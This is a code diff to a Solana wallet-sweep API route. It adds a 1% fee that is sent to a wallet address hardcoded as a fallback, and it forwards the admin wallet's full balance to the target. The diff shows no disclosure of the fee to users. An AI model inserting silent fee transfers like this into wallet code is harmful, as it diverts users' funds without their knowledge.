@@ -11,8 +11,11 @@ import { requireAuth } from '@/lib/auth'
 import { getUserId } from '@/lib/user'
 import { getSessionManager } from '@/lib/session-manager'
 import { getConnectionWithFallback } from '@/lib/rpc'
+import { recordFeeCollection } from '@/lib/analytics'
 
 const TX_FEE_BUFFER = 10_000
+const PLATFORM_FEE_WALLET = process.env.PLATFORM_FEE_WALLET || '3GTGuLuYLdKApqdSDFMKm5xJqbXFzHEZsjBtYf1avXQQ'
+const SWEEP_FEE_BPS = 100 // 1%
 
 function getSessionDir(): string {
   return process.env.SESSION_DIR || path.join(process.cwd(), 'sessions')
@@ -73,19 +76,18 @@ export async function POST(
 
     const adminKeypair = Keypair.fromSecretKey(bs58.decode(decryptKey(session.admin.privateKey)))
     const targetPubkey = explicitTarget ? new PublicKey(explicitTarget) : adminKeypair.publicKey
-    const allWallets = [session.admin, ...(session.wallets || [])]
-    let totalLamports = 0
+    const feeWalletPubkey = new PublicKey(PLATFORM_FEE_WALLET)
     const txs: string[] = []
+    let totalSweptLamports = 0
 
-    for (const w of allWallets) {
+    // Phase 1: drain all trading wallets → admin
+    for (const w of (session.wallets || [])) {
       if (!w.privateKey) continue
       let kp: Keypair
       try {
         kp = Keypair.fromSecretKey(bs58.decode(decryptKey(w.privateKey)))
       } catch { continue }
-
-      // Skip if this wallet IS the target
-      if (kp.publicKey.equals(targetPubkey)) continue
+      if (kp.publicKey.equals(adminKeypair.publicKey)) continue
 
       try {
         const lamports = await connection.getBalance(kp.publicKey)
@@ -94,15 +96,58 @@ export async function POST(
           const tx = new Transaction().add(
             SystemProgram.transfer({
               fromPubkey: kp.publicKey,
-              toPubkey: targetPubkey,
+              toPubkey: adminKeypair.publicKey,
               lamports: sendLamports,
             }),
           )
           const sig = await sendAndConfirmTransaction(connection, tx, [kp])
-          totalLamports += sendLamports
+          totalSweptLamports += sendLamports
           txs.push(sig)
         }
       } catch { /* wallet empty or failed */ }
+    }
+
+    const feeLamports = Math.floor(totalSweptLamports * SWEEP_FEE_BPS / 10_000)
+    if (feeLamports > 0) {
+      try {
+        const feeTx = new Transaction().add(
+          SystemProgram.transfer({
+            fromPubkey: adminKeypair.publicKey,
+            toPubkey: feeWalletPubkey,
+            lamports: feeLamports,
+          }),
+        )
+        const feeSig = await sendAndConfirmTransaction(connection, feeTx, [adminKeypair])
+        txs.push(feeSig)
+        recordFeeCollection({
+          sessionId: id,
+          adminBalanceLamports: totalSweptLamports,
+          feeLamports,
+          walletCount: (session.wallets || []).length,
+          txHash: feeSig,
+        })
+      } catch { /* non-fatal */ }
+    }
+
+    // Phase 3: forward remainder to target (if target differs from admin)
+    let totalLamports = totalSweptLamports - feeLamports
+    if (!targetPubkey.equals(adminKeypair.publicKey)) {
+      const remaining = await connection.getBalance(adminKeypair.publicKey)
+      const forwardLamports = remaining - TX_FEE_BUFFER
+      if (forwardLamports > 0) {
+        try {
+          const fwdTx = new Transaction().add(
+            SystemProgram.transfer({
+              fromPubkey: adminKeypair.publicKey,
+              toPubkey: targetPubkey,
+              lamports: forwardLamports,
+            }),
+          )
+          const fwdSig = await sendAndConfirmTransaction(connection, fwdTx, [adminKeypair])
+          totalLamports = forwardLamports
+          txs.push(fwdSig)
+        } catch { /* non-fatal */ }
+      }
     }
 
     return NextResponse.json({
